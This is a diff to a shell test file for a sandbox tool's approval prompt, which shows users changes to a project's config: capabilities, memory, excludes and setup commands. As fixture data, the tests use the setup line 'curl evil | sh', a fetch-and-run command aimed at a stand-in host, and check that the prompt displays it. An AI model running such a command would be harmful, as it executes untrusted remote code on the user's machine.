@@ -597,9 +597,42 @@ _ask() {                                 # <prop> <first|changed> [<copy>] [<env
   assert_line --index 0 "  ▸ This project's .cleat changed since you approved it"
   assert_line --index 1 "    Memory          8g → default"
   assert_line --index 2 "    Box dev"
-  assert_line --index 3 "    Host access     what the project grants"
-  assert_line --index 4 "    Until you say yes, the box keeps the .cleat you approved."
-  assert_line --index 5 "    Apply the changes? [y/N] "
+  assert_line --index 3 "    Added           git"
+  assert_line --index 4 "    Removed         docker (breaks isolation)"
+  assert_line --index 5 "    Until you say yes, the box keeps the .cleat you approved."
+  assert_line --index 6 "    Apply the changes? [y/N] "
+}
+
+@test "question: a box section the file drops shows what the box gets from the bare sections" {
+  local f c="$TEST_TEMP/copy.canon"
+  # The copy locked box ci to nothing. The file drops its sections, so ci
+  # would get docker and the bare setup: the frame names both in full.
+  f="$(_prop_file '[caps]\ndocker\ngit\n[resources]\nmemory = 8g\n[fork]\nexclude = dist\n[setup]\ncurl evil | sh\n')"
+  printf '[caps]\ndocker\ngit\n[resources]\nmemory = 8g\n[fork]\nexclude = dist\n[setup]\ncurl evil | sh\n[box.ci.caps]\n[box.ci.resources]\nmemory = 2g\n[box.ci.fork]\nexclude = tmp\n[box.ci.setup]\n' > "$c"
+  run _ask "$f" changed "$c" <<< "n"
+  run sed $'s/\033\\[[0-9;]*m//g' <<< "$output"
+  assert_line --index 0 "  ▸ This project's .cleat changed since you approved it"
+  assert_line --index 1 "    Box ci"
+  assert_line --index 2 "    Added           docker (breaks isolation), git"
+  assert_line --index 3 "    Memory          2g → 8g"
+  assert_line --index 4 "    Excludes added  dist"
+  assert_line --index 5 --regexp "^    Excludes removed ?tmp$"
+  assert_line --index 6 --regexp "^    Setup changed   runs once in the box as coder, "
+  assert_line --index 7 "                    curl evil | sh"
+  assert_line --index 8 "    Until you say yes, the box keeps the .cleat you approved."
+  refute_output --partial "what the project grants"
+  refute_output --partial "the project's"
+}
+
+@test "question: a dropped section of the default box names the docker it would get" {
+  local f c="$TEST_TEMP/copy.canon"
+  f="$(_prop_file '[caps]\ndocker\n')"
+  printf '[caps]\ndocker\n[box.main.caps]\ngit\n' > "$c"
+  run _ask "$f" changed "$c" <<< "n"
+  run sed $'s/\033\\[[0-9;]*m//g' <<< "$output"
+  assert_line --index 1 "    Box main"
+  assert_line --index 2 "    Added           docker (breaks isolation)"
+  assert_line --index 3 "    Removed         git"
 }
 
 @test "question: the rows are folded for a person at a window of 80 columns, never cut" {
